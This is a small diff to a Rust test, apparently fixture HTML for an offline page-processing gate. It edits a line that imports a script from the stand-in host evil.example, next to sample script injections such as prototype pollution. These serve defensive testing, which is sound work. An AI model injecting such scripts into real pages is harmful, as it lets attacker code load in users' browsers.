@@ -1758,7 +1758,7 @@ fn offline_top100_corpus_gate_and_pareto_invariants() {
                 "<script>document.createElement('script');</script>",
                 "<script>document.createElement('style');</script>",
                 "<script>Element.prototype.polluted = 1;</script>",
-                "<script>import('https://evil.example/x.js');</script>",
+                "<script>window.import('https://evil.example/x.js');</script>",
                 "</body></html>",
             ),
             offline_css: "#sec{color:#111111;}",
